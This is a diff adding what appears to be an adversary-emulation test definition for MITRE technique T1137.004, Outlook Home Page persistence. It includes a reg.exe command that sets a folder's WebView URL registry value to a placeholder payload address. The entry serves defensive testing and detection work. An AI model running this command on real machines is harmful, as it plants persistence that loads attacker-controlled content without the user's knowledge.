@@ -1,0 +1,13 @@
+{
+  "ID": "T1137.004",
+  "Title": "Office Application Startup: Outlook Home Page",
+  "Description": "This technique covers abusing Outlook's Home Page feature to achieve persistence by configuring a folder to load an attacker-controlled URL containing a malicious payload whenever that folder is viewed.",
+  "atomic_tests": [
+    {
+      "title": "Install Outlook Home Page Persistence",
+      "auto_generated_guid": "7a91ad51-e6d2-4d43-9471-f26362f5738e",
+      "description": "Sets the Outlook Home Page registry value for a folder so Outlook retrieves a malicious payload URL each time the folder is viewed.",
+      "command": "reg.exe add HKCU\\Software\\Microsoft\\Office\\#{outlook_version}\\Outlook\\WebView\\#{outlook_folder} /v URL /t REG_SZ /d #{url} /f\n"
+    }
+  ]
+}
